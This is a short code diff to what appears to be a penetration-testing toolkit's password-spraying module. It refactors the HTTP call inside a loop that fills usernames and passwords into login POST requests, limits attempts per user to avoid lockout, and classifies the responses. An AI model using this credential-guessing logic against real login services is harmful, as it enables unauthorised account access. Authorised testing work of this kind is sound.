@@ -1,4 +1,4 @@
-import { fetchUrl } from "../core/http.js";
+import { request, type FetchResult } from "../core/http.js";
 import { writeArtifact } from "../core/artifacts.js";
 
 /** Lockout-aware password spray: few passwords across many users instead of
@@ -77,7 +77,7 @@ export const sprayPasswords = async (input: SprayInput): Promise<SprayResult> =>
     for (const pass of input.passwords) {
       if (attempts >= perUser) break;
       const body = input.bodyTemplate.replaceAll("{USER}", enc(user)).replaceAll("{EMAIL}", enc(user)).replaceAll("{PASS}", enc(pass));
-      const r = await fetchUrl(input.url, { method: "POST", body, headers: headers(), maxAttempts: 1, redirect: "manual", proxy: input.proxy, timeoutMs: input.timeoutMs ?? 10_000, maxBytes: 256 * 1024 });
+      const r = await request(input.url, { method: "POST", body, headers: headers(), proxy: input.proxy, timeoutMs: input.timeoutMs ?? 10_000, maxBytes: 256 * 1024 });
       attempts++;
       tried++;
       const cls = classify(input, r.status, r.headers, r.body);
